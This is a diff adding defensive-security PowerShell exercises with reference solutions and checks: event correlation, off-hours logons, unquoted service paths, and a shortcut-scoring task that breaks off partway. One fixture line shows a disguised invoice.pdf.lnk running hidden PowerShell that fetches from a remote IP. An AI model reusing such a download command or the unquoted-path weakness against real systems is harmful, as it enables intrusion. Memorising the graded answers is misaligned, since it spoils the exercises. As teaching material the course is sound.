@@ -1582,11 +1582,188 @@ Case-insensitive defaults (`-eq`, `-match`, `-like`, `-contains`) are friendly f
 - case main: Checks every password
 - require /cnotmatch|cmatch/: Use a case-sensitive operator (-cmatch or -cnotmatch) for the letter checks.
 
+@@@ level ps-53
+title: Try, try again
+act: 2
+concepts: while loops, counters
+read: ps-loops
+
+## learn
+
+`foreach` goes through a list. `while` keeps going **for as long as a test is true**. Use it when you do not know how many times you will need.
+
+```powershell run
+$water = 10
+while ($water -gt 0) {
+    "$water litres left"
+    $water = $water - 4
+}
+"empty"
+```
+
+Something inside the loop has to change, or it never ends. Here, `$water` gets smaller each time.
+
+## brief
+
+`Get-DoublingTime` works out how long an outbreak takes to reach every machine. One machine is infected at the start, and the number **doubles** every hour, but can never be more than `$Total`.
+
+Return a line for each hour until every machine is infected. For `16`:
+
+```text
+hour 1: 2
+hour 2: 4
+hour 3: 8
+hour 4: 16
+```
+
+## starter
+
+```powershell starter
+function Get-DoublingTime {
+    param([int]$Total)
+    $infected = 1
+    $hour = 0
+
+    # While infected is less than the total: add an hour, double, and write a line.
+}
+```
+
+## solution
+
+```powershell solution
+function Get-DoublingTime {
+    param([int]$Total)
+    $infected = 1
+    $hour = 0
+
+    while ($infected -lt $Total) {
+        $hour++
+        $infected = $infected * 2
+        if ($infected -gt $Total) { $infected = $Total }
+        "hour ${hour}: $infected"
+    }
+}
+```
+
+```powershell tail
+Get-DoublingTime 16
+"---"
+Get-DoublingTime 100
+"---"
+@(Get-DoublingTime 1).Count
+```
+
+## hints
+
+- The loop is `while ($infected -lt $Total) { ... }`.
+- If doubling takes you past the total, set `$infected` to the total.
+- In text, write `${hour}:` with curly brackets. Without them, PowerShell thinks the colon is part of the name.
+
+## debrief
+
+100 machines take 7 hours, and 100,000 would take only 17. That is why cutting a network off early is worth more than cutting it off well.
+
+## check
+
+- case main: 16, 100 and a single machine
+- require /\b(while|do|for)\b/i: Use a loop.
+
+@@@ level ps-54
+title: Straight columns
+act: 2
+concepts: -f, format strings
+read: ps-strings
+
+## learn
+
+The `-f` operator fills the gaps in a piece of text. `{0}` is the first value after it, and `{1}` is the second.
+
+```powershell run
+"{0} costs {1}" -f "tea", 2
+"{0,-8}|{1,4}" -f "tea", 2
+"{0,-8}|{1,4}" -f "coffee", 13
+"{0:D3} {1:N1}" -f 7, 2.25
+```
+
+A number after a comma sets the width: `-8` starts on the left, and `4` is pushed to the right. After a colon comes the style. `D3` is at least three digits, and `N1` has one decimal place.
+
+## brief
+
+Each line of `disks.csv` has a server, its size and how much is used. Print a table: the server on the left in **10** characters, then the share that is used, on the right in **6**, with one decimal place and a percent sign after it:
+
+```text
+web01       50.0%
+db02        81.3%
+```
+
+## files
+
+```file disks.csv
+Server,Size,Used
+web01,200,100
+db02,150,122
+```
+
+```file disks.csv case=full
+Server,Size,Used
+mail01,80,80
+backup,3000,10
+```
+
+## starter
+
+```powershell starter
+foreach ($disk in Import-Csv disks.csv) {
+    $share = [int]$disk.Used / [int]$disk.Size * 100
+    "$($disk.Server) $share%"
+}
+```
+
+## solution
+
+```powershell solution
+foreach ($disk in Import-Csv disks.csv) {
+    $share = [int]$disk.Used / [int]$disk.Size * 100
+    "{0,-10}{1,6:N1}%" -f $disk.Server, $share
+}
+```
+
+## hints
+
+- The sum is done. Only the last line needs to change.
+- A gap can have a width **and** a style: `{1,6:N1}`.
+- Put it together: `"{0,-10}{1,6:N1}%" -f $disk.Server, $share`
+
+## debrief
+
+`Import-Csv` gives you text, even for numbers. That is why the sum starts with `[int]`.
+
+## check
+
+- case main: Two servers
+- case full: Completely full, and almost empty
+
 @@@ level ps-21
 title: Watch rota
 act: 2
 concepts: for, foreach, %, format strings
 read: ps-basics, ps-strings
+
+## learn
+
+A `for` loop can count. In the brackets, say where to start, when to stop and how to move on.
+
+```powershell run
+$seats = "left", "middle", "right"
+for ($i = 0; $i -lt 5; $i++) {
+    "person $i sits on the $($seats[$i % 3])"
+}
+"{0:D2}:{1:D2}" -f 7, 5
+```
+
+`%` gives the remainder of a division. `$i % 3` goes 0, 1, 2, 0, 1 and so on, so it walks round a list of three for ever.
+
+`"{0:D2}" -f 7` gives `07`: at least two digits.
 
 ## brief
 
@@ -1648,11 +1825,109 @@ The remainder operator is how you go round and round a list: rotas, load balanci
 
 - case main: Three names, one name and no hours
 
+@@@ level ps-55
+title: Only what you need
+act: 2
+concepts: [pscustomobject], Select-Object, new columns
+read: ps-objects, ps-pipeline
+
+## learn
+
+You can make your own objects with `[pscustomobject]`. Return those from a function instead of text, and other commands can sort and filter them.
+
+```powershell run
+$pets = @(
+    [pscustomobject]@{ Name = "Tom"; Age = 4 }
+    [pscustomobject]@{ Name = "Rex"; Age = 11 }
+)
+$old = $pets | Where-Object { $_.Age -gt 5 }
+$old.Name
+$pets | Sort-Object Age -Descending | ForEach-Object { "$($_.Name) is $($_.Age)" }
+```
+
+## brief
+
+`Get-Process` gives far more than you need. Write `Get-MemoryUse`. For each process, it returns an object with two properties:
+
+- `Name`: the process name
+- `MB`: the `WorkingSet64` in megabytes, as a whole number
+
+Return them **biggest first**. `1MB` is a number that PowerShell knows, and `[math]::Round()` gets rid of the decimals.
+
+## files
+
+```file /host/ps/Get-Process.json
+[
+  {"Id": 812, "ProcessName": "svchost", "WorkingSet64": 20971520},
+  {"Id": 4120, "ProcessName": "chrome", "WorkingSet64": 524812345},
+  {"Id": 991, "ProcessName": "notepad", "WorkingSet64": 7340032}
+]
+```
+
+## starter
+
+```powershell starter
+function Get-MemoryUse {
+    foreach ($process in Get-Process) {
+        "$($process.ProcessName) $($process.WorkingSet64)"
+    }
+}
+```
+
+## solution
+
+```powershell solution
+function Get-MemoryUse {
+    $rows = foreach ($process in Get-Process) {
+        [pscustomobject]@{
+            Name = $process.ProcessName
+            MB   = [math]::Round($process.WorkingSet64 / 1MB)
+        }
+    }
+    $rows | Sort-Object MB -Descending
+}
+```
+
+```powershell tail
+foreach ($row in Get-MemoryUse) { "$($row.Name): $($row.MB) MB" }
+"most: $((Get-MemoryUse)[0].Name)"
+```
+
+## hints
+
+- Inside the loop, write `[pscustomobject]@{ Name = ...; MB = ... }`.
+- The size is `[math]::Round($process.WorkingSet64 / 1MB)`.
+- Catch the loop's output with `$rows = foreach ...`, then pipe `$rows` to `Sort-Object MB -Descending`.
+
+## debrief
+
+Text is the end of the road. Objects can go on to be sorted, saved with `Export-Csv` or compared with yesterday's.
+
+## check
+
+- case main: Three processes
+
 @@@ level ps-22
 title: Sort by kind
 act: 2
 concepts: switch, -Wildcard, -Regex, default
 read: ps-switch
+
+## learn
+
+`switch` tests one value against many patterns. It does **not** stop at the first match, so add `break` when you want one answer.
+
+```powershell run
+foreach ($pet in "Tom.cat", "rex.dog", "ann") {
+    switch -Wildcard ($pet) {
+        "*.cat" { "$pet purrs"; break }
+        "*.dog" { "$pet barks"; break }
+        default { "$pet says hello" }
+    }
+}
+```
+
+`-Regex` uses patterns instead of wildcards: `'\.(cat|dog)$'` is a real dot, then either word, at the very end. Put the most particular test first.
 
 ## brief
 
@@ -1715,11 +1990,225 @@ Falling through to the next match surprises people who know `switch` from other 
 - case main: Eight file names
 - require /switch/: Use a switch statement.
 
+@@@ level ps-56
+title: Good manners
+act: 2
+concepts: param, defaults, [switch], Mandatory
+read: ps-functions, ps-validation
+
+## learn
+
+A good function says what it needs. In `param( )`, a parameter can have a type and a **default**. A `[switch]` is off unless you mention it.
+
+```powershell run
+function Get-Order {
+    param(
+        [string]$Drink,
+        [string]$Size = "small",
+        [switch]$Sugar
+    )
+    $text = "$Size $Drink"
+    if ($Sugar) { $text += " with sugar" }
+    $text
+}
+Get-Order -Drink "tea"
+Get-Order -Drink "tea" -Size "large"
+Get-Order -Drink "coffee" -Sugar
+```
+
+Write `[Parameter(Mandatory)]` before a parameter that people must give.
+
+## brief
+
+Write `Format-Alert` with these parameters:
+
+- `-HostName`: text, and it must be given
+- `-Level`: text, `info` unless given
+- `-Count`: a whole number, 1 unless given
+- `-Loud`: a switch
+
+It returns `[INFO] web01`, with the level in capitals. Add ` (x3)` when the count is more than 1. With `-Loud`, add `!!!` to the very end.
+
+## starter
+
+```powershell starter
+function Format-Alert {
+    param([string]$HostName)
+    "[INFO] $HostName"
+}
+```
+
+## solution
+
+```powershell solution
+function Format-Alert {
+    param(
+        [Parameter(Mandatory)][string]$HostName,
+        [string]$Level = "info",
+        [int]$Count = 1,
+        [switch]$Loud
+    )
+    $text = "[$($Level.ToUpper())] $HostName"
+    if ($Count -gt 1) { $text += " (x$Count)" }
+    if ($Loud) { $text += "!!!" }
+    $text
+}
+```
+
+```powershell tail
+Format-Alert -HostName "web01"
+Format-Alert -HostName "web01" -Level "high" -Loud
+Format-Alert -Count 3 -HostName "db02"
+Format-Alert "db02" "low" 2 -Loud
+```
+
+## hints
+
+- Give each parameter its own line in `param( )`, with a comma after all but the last.
+- `$Level.ToUpper()` makes capitals. Inside text, it needs `$( )` round it.
+- Build the text in steps, with `+=`.
+
+## debrief
+
+Because the parameters have names, nobody has to remember their order. `Format-Alert -Count 3 -HostName db02` explains itself.
+
+## check
+
+- case main: Four different calls
+- require /\[switch\]/i: Make -Loud a switch.
+
+@@@ level ps-57
+title: Before and after
+act: 2
+concepts: Compare-Object, SideIndicator
+read: ps-collections, ps-pipeline
+
+## learn
+
+`Compare-Object` compares two lists. It returns only the differences, and an arrow that says which list each one is in.
+
+```powershell run
+$mine = "tea", "milk", "jam"
+$yours = "milk", "rice"
+
+foreach ($item in Compare-Object $mine $yours) {
+    "$($item.InputObject) $($item.SideIndicator)"
+}
+```
+
+`<=` means it is only in the first list, and `=>` means it is only in the second. Things that are in both are left out.
+
+## brief
+
+`before.txt` and `after.txt` list the programs on a computer, in no special order. Print what was added and then what was removed, each group in alphabetical order:
+
+```text
+added: QuickSupport
+removed: Defender Agent
+```
+
+If they are the same, print `no changes`.
+
+## files
+
+```file before.txt
+Office
+Defender Agent
+Browser
+```
+
+```file after.txt
+Browser
+Office
+QuickSupport
+```
+
+```file before.txt case=many
+Zip
+Atlas
+Browser
+```
+
+```file after.txt case=many
+Browser
+Viewer
+Backup
+```
+
+```file before.txt case=same
+Office
+Browser
+```
+
+```file after.txt case=same
+Browser
+Office
+```
+
+## starter
+
+```powershell starter
+$before = Get-Content before.txt
+$after = Get-Content after.txt
+
+Compare-Object $before $after
+```
+
+## solution
+
+```powershell solution
+$before = Get-Content before.txt
+$after = Get-Content after.txt
+
+$changes = @(Compare-Object $before $after | Sort-Object InputObject)
+if ($changes.Count -eq 0) { "no changes" }
+foreach ($change in $changes) {
+    if ($change.SideIndicator -eq "=>") { "added: $($change.InputObject)" }
+}
+foreach ($change in $changes) {
+    if ($change.SideIndicator -eq "<=") { "removed: $($change.InputObject)" }
+}
+```
+
+## hints
+
+- Keep the result in a variable, inside `@( )` so that you can count it.
+- `=>` is only in the second list, so it was added.
+- Go through the changes twice: once for what was added, and once for what was removed.
+
+## debrief
+
+A remote control tool arrives and the antivirus goes. Neither proves anything alone. On the same day, they are worth a phone call.
+
+## check
+
+- case main: One in, one out
+- case many: Two of each
+- case same: Same list, different order
+
 @@@ level ps-23
 title: Expect trouble
 act: 2
 concepts: try, catch, finally, throw
 read: ps-errors
+
+## learn
+
+`throw` stops with an error of your own. `try` runs something that might fail, `catch` deals with it, and `finally` runs **whatever happens**.
+
+```powershell run
+function Get-Half([int]$n) {
+    if ($n % 2 -ne 0) { throw "$n is odd" }
+    $n / 2
+}
+foreach ($n in 8, 7) {
+    try { "half is $(Get-Half $n)" }
+    catch { "problem: $($_.Exception.Message)" }
+    finally { "tried $n" }
+}
+```
+
+In `catch`, `$_` is the error. The loop carries on, because each problem is caught inside it.
 
 ## brief
 
@@ -1797,11 +2286,117 @@ Many cmdlets report problems without stopping, and `catch` never sees those. Add
 - case main: Good, bad and borderline ports
 - require /\bfinally\b/: Use finally for the line that must always print.
 
+@@@ level ps-58
+title: How long ago?
+act: 2
+concepts: [datetime], subtracting dates, .Days
+read: ps-dates
+
+## learn
+
+`[datetime]` turns text into a real date. Take one date from another and you get a length of time.
+
+```powershell run
+$start = [datetime]"2025-03-01"
+$end = [datetime]"2025-03-14 12:00"
+
+$gap = $end - $start
+$gap.Days
+$gap.TotalHours
+$start.AddDays(7).ToString("yyyy-MM-dd")
+$end -gt $start
+```
+
+`Days` is the whole days only. `TotalHours` is the entire length, in hours. Dates can be compared like numbers.
+
+## brief
+
+Passwords should change every **90 days**. For each user in `users.csv`, work out how old their password is on **14 March 2025**. Print the ones **over** 90 days, oldest first:
+
+```text
+svc_backup 743 days
+ana 104 days
+```
+
+## files
+
+```file users.csv
+Name,PasswordSet
+ana,2024-11-30
+ben,2025-02-01
+svc_backup,2023-03-02
+```
+
+```file users.csv case=edges
+Name,PasswordSet
+cat,2024-12-14
+dan,2024-12-13
+eve,2025-03-14
+fay,2024-02-29
+```
+
+## starter
+
+```powershell starter
+$today = [datetime]"2025-03-14"
+
+foreach ($user in Import-Csv users.csv) {
+    "$($user.Name) $($user.PasswordSet)"
+}
+```
+
+## solution
+
+```powershell solution
+$today = [datetime]"2025-03-14"
+
+$old = foreach ($user in Import-Csv users.csv) {
+    $days = ($today - [datetime]$user.PasswordSet).Days
+    if ($days -gt 90) {
+        [pscustomobject]@{ Name = $user.Name; Days = $days }
+    }
+}
+$old | Sort-Object Days -Descending | ForEach-Object { "$($_.Name) $($_.Days) days" }
+```
+
+## hints
+
+- The age is `($today - [datetime]$user.PasswordSet).Days`.
+- To sort at the end, make an object for each old password instead of printing it straight away.
+- Then sort by `Days` with `-Descending`, and print.
+
+## debrief
+
+Look at who is at the top. Service accounts are often forgotten, and often powerful. Many experts now say people should change a password only when it may have leaked, but an old one on a service account is still worth finding.
+
+## check
+
+- case main: Three accounts
+- case edges: Exactly 90 days, and a leap year
+
 @@@ level ps-24
 title: All the way down
 act: 2
 concepts: recursion, hashtables, -is
 read: ps-recursion, ps-collections
+
+## learn
+
+A **recursive** function calls itself on a smaller part of the problem.
+
+```powershell run
+function Get-Total($box) {
+    $total = 0
+    foreach ($key in $box.Keys) {
+        if ($box[$key] -is [hashtable]) { $total += Get-Total $box[$key] }
+        else { $total += $box[$key] }
+    }
+    $total
+}
+Get-Total @{ pens = 3; tin = @{ keys = 2; bag = @{ coins = 5 } } }
+```
+
+`-is [hashtable]` asks whether a value is another box. If so, the same function counts what is in it. If not, it stops there.
 
 ## brief
 
@@ -1877,6 +2472,23 @@ title: Queue and stack
 act: 2
 concepts: Queue, Stack, Push, Enqueue
 read: ps-structures
+
+## learn
+
+A **stack** is a pile: you take off the last thing you put on. A **queue** is a line of people: the first to arrive is served first.
+
+```powershell run
+$pile = [System.Collections.Generic.Stack[string]]::new()
+$pile.Push("blue"); $pile.Push("red")
+$pile.Pop()
+
+$line = [System.Collections.Generic.Queue[string]]::new()
+$line.Enqueue("ana"); $line.Enqueue("ben")
+$line.Dequeue()
+"$($pile.Count) plate, $($line.Count) person"
+```
+
+Brackets match like a stack: the last one opened is the first to close. A queue finds the **shortest** way through a network, because it visits everything one step away before anything two steps away.
 
 ## brief
 
@@ -2231,6 +2843,86 @@ Parsing `Message` works everywhere but is fragile: the text is localised, so a G
 - case quiet: No failures at all
 - require /FilterHashtable/: Filter at the source with -FilterHashtable.
 
+@@@ level ps-59
+title: Gone quiet
+act: 3
+concepts: grouping, latest time, dates
+read: ps-dates, ps-collections
+
+## brief
+
+Every computer sends a heartbeat. Each line of `heartbeats.csv` has a `Time` and a `Computer`, in no special order. Find computers whose **latest** heartbeat is **more than 30 minutes** before the latest one in the whole file:
+
+```text
+WS-007 last seen 07:15 (105 minutes ago)
+```
+
+Print them longest silence first. If they are all fine, print `all computers reporting`.
+
+## files
+
+```file heartbeats.csv
+Time,Computer
+2025-03-14 08:50,WS-001
+2025-03-14 07:15,WS-007
+2025-03-14 09:00,WS-042
+2025-03-14 08:30,WS-013
+2025-03-14 07:00,WS-007
+2025-03-14 06:00,WS-001
+2025-03-14 08:29,WS-020
+```
+
+```file heartbeats.csv case=fine
+Time,Computer
+2025-03-14 00:10,WS-001
+2025-03-13 23:45,WS-002
+```
+
+## starter
+
+```powershell starter
+$latest = @{}
+foreach ($row in Import-Csv heartbeats.csv) {
+    $time = [datetime]$row.Time
+}
+```
+
+## solution
+
+```powershell solution
+$latest = @{}
+foreach ($row in Import-Csv heartbeats.csv) {
+    $time = [datetime]$row.Time
+    if (-not $latest.ContainsKey($row.Computer) -or $time -gt $latest[$row.Computer]) {
+        $latest[$row.Computer] = $time
+    }
+}
+
+$now = $latest.Values | Sort-Object | Select-Object -Last 1
+$quiet = @($latest.Keys | Where-Object { ($now - $latest[$_]).TotalMinutes -gt 30 } | Sort-Object { $latest[$_] })
+
+if ($quiet.Count -eq 0) { "all computers reporting" }
+foreach ($computer in $quiet) {
+    $minutes = ($now - $latest[$computer]).TotalMinutes
+    "$computer last seen $($latest[$computer].ToString('HH:mm')) ($minutes minutes ago)"
+}
+```
+
+## hints
+
+- Keep the newest time for each computer in a hashtable. Only replace it when the new time is later.
+- "Now" is the latest of all those times.
+- `($now - $time).TotalMinutes` is the length of the silence. `Minutes` alone would drop the hours.
+
+## debrief
+
+A silent computer may be switched off, or somebody may have switched off the thing that was watching it. Either way, silence is worth an alert of its own.
+
+## check
+
+- case main: Two quiet computers, and one at exactly 30
+- case fine: Either side of midnight
+
 @@@ level ps-10
 title: Defang
 act: 3
@@ -2306,6 +2998,85 @@ Defanging (`hxxp`, `[.]`) is standard practice in tickets, chat and reports: mai
 
 - case main: The reported email
 - case more: Punctuation and capitals
+
+@@@ level ps-60
+title: Night shift
+act: 3
+concepts: DayOfWeek, hours, Import-Csv
+read: ps-dates, ps-csv
+
+## brief
+
+The office is open **Monday to Friday, 07:00 to 19:00**. From `logons.csv`, print every logon outside those hours, in the order given, with the reason:
+
+```text
+ana 2025-03-15 10:20 weekend
+ben 2025-03-14 02:41 night
+```
+
+07:00 is inside and 19:00 is outside. A night logon on a weekend is `weekend`. Accounts that start with `svc_` work at all hours, so skip them. Finish with `2 to check`.
+
+## files
+
+```file logons.csv
+User,Time
+ana,2025-03-14 08:59
+ana,2025-03-15 10:20
+svc_backup,2025-03-14 02:00
+ben,2025-03-14 02:41
+```
+
+```file logons.csv case=edges
+User,Time
+cat,2025-03-17 07:00
+cat,2025-03-17 06:59
+dan,2025-03-14 18:59
+dan,2025-03-14 19:00
+svcadmin,2025-03-16 03:00
+```
+
+## starter
+
+```powershell starter
+foreach ($logon in Import-Csv logons.csv) {
+    $time = [datetime]$logon.Time
+    "$($logon.User) $($time.DayOfWeek) $($time.Hour)"
+}
+```
+
+## solution
+
+```powershell solution
+$count = 0
+foreach ($logon in Import-Csv logons.csv) {
+    if ($logon.User -like "svc_*") { continue }
+    $time = [datetime]$logon.Time
+    $reason = $null
+    if ($time.DayOfWeek -in "Saturday", "Sunday") { $reason = "weekend" }
+    elseif ($time.Hour -lt 7 -or $time.Hour -ge 19) { $reason = "night" }
+    if ($reason) {
+        "$($logon.User) $($logon.Time) $reason"
+        $count++
+    }
+}
+"$count to check"
+```
+
+## hints
+
+- Run the starter to see what `DayOfWeek` and `Hour` give you.
+- Test the weekend first, so that it wins.
+- 19:00 has an `Hour` of 19, so the night starts at `-ge 19`.
+- `continue` skips the rest of this turn.
+
+## debrief
+
+A rule like this needs to know your people. Someone working late before a deadline is not an attack, but `svcadmin` on a Sunday, an account name made to **look** like a service, may well be.
+
+## check
+
+- case main: One night, one weekend
+- case edges: On the hour, and a lookalike service account
 
 @@@ level ps-11
 title: Alert queue
@@ -3143,6 +3914,80 @@ $null = & $a
 - case main: Retries, a filter and two counters
 - forbid /Where-Object|\|\s*\?/i: Write the filter yourself, without Where-Object.
 
+@@@ level ps-61
+title: Keep knocking
+act: 4
+concepts: script blocks, try, retries, backoff
+read: ps-errors, ps-functions
+
+## brief
+
+Networks fail for a moment and then work. Write `Invoke-Retry` to deal with that:
+
+- `-Action` is a script block to run
+- `-Times` is the most attempts to make, 3 unless given
+- if the action works, return its result and stop
+- if it throws, write `attempt <n> failed: <message>` with `Write-Host`. Before trying again, write `waiting <s>s`, where the wait starts at 1 and **doubles** each time
+- if the last attempt fails too, **throw** `gave up after <n> attempts`
+
+Do not really wait: just write the line.
+
+## starter
+
+```powershell starter
+function Invoke-Retry {
+    param([scriptblock]$Action, [int]$Times = 3)
+    & $Action
+}
+```
+
+## solution
+
+```powershell solution
+function Invoke-Retry {
+    param([scriptblock]$Action, [int]$Times = 3)
+    $wait = 1
+    for ($attempt = 1; $attempt -le $Times; $attempt++) {
+        try {
+            return & $Action
+        }
+        catch {
+            Write-Host "attempt $attempt failed: $($_.Exception.Message)"
+        }
+        if ($attempt -lt $Times) {
+            Write-Host "waiting ${wait}s"
+            $wait = $wait * 2
+        }
+    }
+    throw "gave up after $Times attempts"
+}
+```
+
+```powershell tail
+$script:calls = 0
+$result = Invoke-Retry -Action { $script:calls++; if ($script:calls -lt 3) { throw "timeout $($script:calls)" }; "connected" }
+"result: $result after $($script:calls) calls"
+"---"
+Invoke-Retry { "first time" }
+"---"
+try { Invoke-Retry -Times 4 -Action { throw "no route" } } catch { "caught: $($_.Exception.Message)" }
+```
+
+## hints
+
+- `& $Action` runs a script block.
+- Put it in a `try`, inside a loop that counts the attempts. `return & $Action` leaves the function as soon as it works.
+- There is no wait after the last attempt.
+- After the loop, everything has failed, so `throw`.
+
+## debrief
+
+Waiting longer each time is kind to a server that is already struggling. Doing the same thing at the same speed for ever is how a small fault becomes a big one.
+
+## check
+
+- case main: Third time lucky, first time, and never
+
 @@@ level ps-33
 title: Break it on purpose
 act: 4
@@ -3479,6 +4324,167 @@ Disabling rather than deleting keeps the evidence (the task XML, author and time
 - case main: This machine's tasks
 - case more: A user's tasks
 
+@@@ level ps-62
+title: Mind the space
+act: 5
+concepts: Win32_Service, quoting, service paths
+read: windows-services, ps-regex
+
+## brief
+
+If a service's path has a space in it and **no quotes**, Windows guesses. For `C:\Program Files\App\svc.exe`, it tries `C:\Program.exe` first. Anyone who can put a file there gets to run it as the service.
+
+`Get-CimInstance Win32_Service` gives each service a `Name`, `PathName` and `StartName`. Find the ones with a space in the path **to the program**, up to and including `.exe`, and no quotes round it. Ignore anything inside `C:\Windows\`, in any capitals. Print them by name:
+
+```text
+AcmeSync runs as LocalSystem: C:\Program Files\Acme\sync.exe
+  Windows tries first: C:\Program.exe
+```
+
+A space after `.exe` is only an argument, and that is fine.
+
+## files
+
+```file /host/ps/Get-CimInstance.json
+[
+  {"CimClass": "Win32_Service", "Name": "Spooler", "PathName": "C:\\Windows\\System32\\spoolsv.exe", "StartName": "LocalSystem"},
+  {"CimClass": "Win32_Service", "Name": "Updater", "PathName": "C:\\Tools\\My Updater\\up.exe -auto", "StartName": "KESTREL\\svc_upd"},
+  {"CimClass": "Win32_Service", "Name": "AcmeSync", "PathName": "C:\\Program Files\\Acme\\sync.exe", "StartName": "LocalSystem"},
+  {"CimClass": "Win32_Service", "Name": "GoodApp", "PathName": "\"C:\\Program Files\\Good\\app.exe\" --run", "StartName": "LocalSystem"},
+  {"CimClass": "Win32_Service", "Name": "Agent", "PathName": "C:\\Agent\\agent.exe --name big box", "StartName": "LocalService"}
+]
+```
+
+```file /host/ps/Get-CimInstance.json case=windows
+[
+  {"CimClass": "Win32_Service", "Name": "Odd", "PathName": "c:\\windows\\Some Folder\\odd.exe", "StartName": "LocalSystem"},
+  {"CimClass": "Win32_Service", "Name": "Deep", "PathName": "D:\\Apps\\v2 beta\\bin dir\\Deep.EXE /x", "StartName": "LocalSystem"}
+]
+```
+
+## starter
+
+```powershell starter
+Get-CimInstance Win32_Service | ForEach-Object { "$($_.Name): $($_.PathName)" }
+```
+
+## solution
+
+```powershell solution
+foreach ($service in Get-CimInstance Win32_Service | Sort-Object Name) {
+    if ($service.PathName -notmatch '^([^"]+?\.exe)') { continue }
+    $program = $Matches[1]
+    if ($program -notlike "* *" -or $program -like "C:\Windows\*") { continue }
+    "$($service.Name) runs as $($service.StartName): $program"
+    "  Windows tries first: $($program.Split(' ')[0]).exe"
+}
+```
+
+## hints
+
+- First cut the arguments off. `-match '^([^"]+?\.exe)'` takes everything up to the first `.exe`, and does not match a path that starts with a quote.
+- Then ask whether what is left has a space in it.
+- What Windows tries first is the part before the first space, with `.exe` on the end.
+
+## debrief
+
+This is an **unquoted service path** (CWE-428). It needs a folder that ordinary users can write to, so check that next. `C:\Tools` is far more likely to be open than `C:\Program Files`.
+
+## check
+
+- case main: Two out of five
+- case windows: Inside Windows, and more than one space
+
+@@@ level ps-63
+title: New in the night
+act: 5
+concepts: Get-WinEvent, joining events, time windows
+read: ps-events, windows-events, windows-accounts
+
+## brief
+
+An attacker who gets in often makes an account and gives it power within minutes. Find accounts that were **created** (event 4720) and then **added to a group** (event 4732) within **10 minutes**.
+
+```text
+svc_help created 02:43:02, added to Administrators after 125 seconds
+```
+
+`Get-WinEvent` returns the newest first. Print the matches in the order the accounts were created. The starter has a helper that reads a value from an event's message.
+
+## files
+
+```file /host/ps/Get-WinEvent.json
+[
+  {"TimeCreated": "2025-03-14T09:05:00Z", "Id": 4732, "LogName": "Security", "Message": "A member was added to a group.\n\nMember:\t\tben\nGroup:\t\tAdministrators"},
+  {"TimeCreated": "2025-03-14T09:00:00Z", "Id": 4732, "LogName": "Security", "Message": "A member was added to a group.\n\nMember:\t\tintern\nGroup:\t\tPrint Operators"},
+  {"TimeCreated": "2025-03-14T08:30:00Z", "Id": 4720, "LogName": "Security", "Message": "A user account was created.\n\nMember:\t\tintern"},
+  {"TimeCreated": "2025-03-14T02:45:07Z", "Id": 4732, "LogName": "Security", "Message": "A member was added to a group.\n\nMember:\t\tsvc_help\nGroup:\t\tAdministrators"},
+  {"TimeCreated": "2025-03-14T02:43:02Z", "Id": 4720, "LogName": "Security", "Message": "A user account was created.\n\nMember:\t\tsvc_help"}
+]
+```
+
+```file /host/ps/Get-WinEvent.json case=two
+[
+  {"TimeCreated": "2025-03-14T04:10:00Z", "Id": 4732, "LogName": "Security", "Message": "A member was added to a group.\n\nMember:\t\ttmp1\nGroup:\t\tRemote Desktop Users"},
+  {"TimeCreated": "2025-03-14T04:05:00Z", "Id": 4732, "LogName": "Security", "Message": "A member was added to a group.\n\nMember:\t\ttmp2\nGroup:\t\tAdministrators"},
+  {"TimeCreated": "2025-03-14T04:04:30Z", "Id": 4720, "LogName": "Security", "Message": "A user account was created.\n\nMember:\t\ttmp2"},
+  {"TimeCreated": "2025-03-14T04:00:00Z", "Id": 4720, "LogName": "Security", "Message": "A user account was created.\n\nMember:\t\ttmp1"},
+  {"TimeCreated": "2025-03-14T03:59:00Z", "Id": 4732, "LogName": "Security", "Message": "A member was added to a group.\n\nMember:\t\ttmp1\nGroup:\t\tUsers"}
+]
+```
+
+## starter
+
+```powershell starter
+function Get-Field($logged, $label) {
+    if ($logged.Message -match "${label}:\s+(.+)") { $Matches[1].Trim() }
+}
+
+foreach ($logged in Get-WinEvent -LogName Security) {
+    "$($logged.TimeCreated.ToString('HH:mm:ss')) $($logged.Id) $(Get-Field $logged 'Member')"
+}
+```
+
+## solution
+
+```powershell solution
+function Get-Field($logged, $label) {
+    if ($logged.Message -match "${label}:\s+(.+)") { $Matches[1].Trim() }
+}
+
+$created = @{}
+$found = foreach ($logged in Get-WinEvent -LogName Security | Sort-Object TimeCreated) {
+    $who = Get-Field $logged "Member"
+    if ($logged.Id -eq 4720) { $created[$who] = $logged.TimeCreated }
+    if ($logged.Id -eq 4732 -and $created.ContainsKey($who)) {
+        $seconds = ($logged.TimeCreated - $created[$who]).TotalSeconds
+        if ($seconds -le 600) {
+            [pscustomobject]@{
+                Created = $created[$who]
+                Text    = "$who created $($created[$who].ToString('HH:mm:ss')), added to $(Get-Field $logged 'Group') after $seconds seconds"
+            }
+        }
+    }
+}
+$found | Sort-Object Created | ForEach-Object { $_.Text }
+```
+
+## hints
+
+- Sort by `TimeCreated` first, so that you read the story forwards.
+- When you see a 4720, remember the time for that name in a hashtable.
+- When you see a 4732, look the name up. If it is there, work out the gap in `.TotalSeconds`.
+- The matches must come out in the order of **creation**, so collect them and sort at the end.
+
+## debrief
+
+`intern` is normal: someone made an account and set it up half an hour later. Joining two dull events by name and time is what turns a log into a story.
+
+## check
+
+- case main: One in the night, one in the morning
+- case two: Overlapping accounts, and exactly 10 minutes
+
 @@@ level ps-16
 title: File integrity
 act: 5
@@ -3776,6 +4782,86 @@ Known text is what breaks it. You guessed that a config starts with `server=`, a
 - case main: The first sample
 - case second: Another key, with a setting missing
 - case nokey: Not a config at all
+
+@@@ level ps-64
+title: Read the shortcut
+act: 6
+concepts: regex, scoring, clues
+read: ps-regex, malware-static
+
+## brief
+
+A shortcut can run a program, so attackers send them in zip files. `shortcuts.csv` lists the `Name`, `Target`, `Arguments` and `Icon` of some. Score each one:
+
+- **3** if the target is `powershell.exe`, `cmd.exe`, `mshta.exe` or `wscript.exe`
+- **2** if the arguments have `http://` or `https://`
+- **2** if the arguments hide the window: `-w hidden` or `-WindowStyle Hidden`
+- **1** if the name pretends to be a document: `.pdf.lnk` or `.docx.lnk`
+- **1** if there are more than 200 characters of arguments
+
+Print those scoring **4 or more**, highest first and then by name, as `6 invoice.pdf.lnk`. Capitals never matter.
+
+## files
+
+```file shortcuts.csv
+Name,Target,Arguments,Icon
+Browser.lnk,C:\Program Files\Browser\browser.exe,https://intranet.example,browser.exe
+invoice.pdf.lnk,C:\Windows\System32\WindowsPowerShell\v1.0\PowerShell.exe,-w hidden -c iwr https://203.0.113.50/a,reader.exe
+Prompt.lnk,C:\Windows\System32\cmd.exe,,cmd.exe
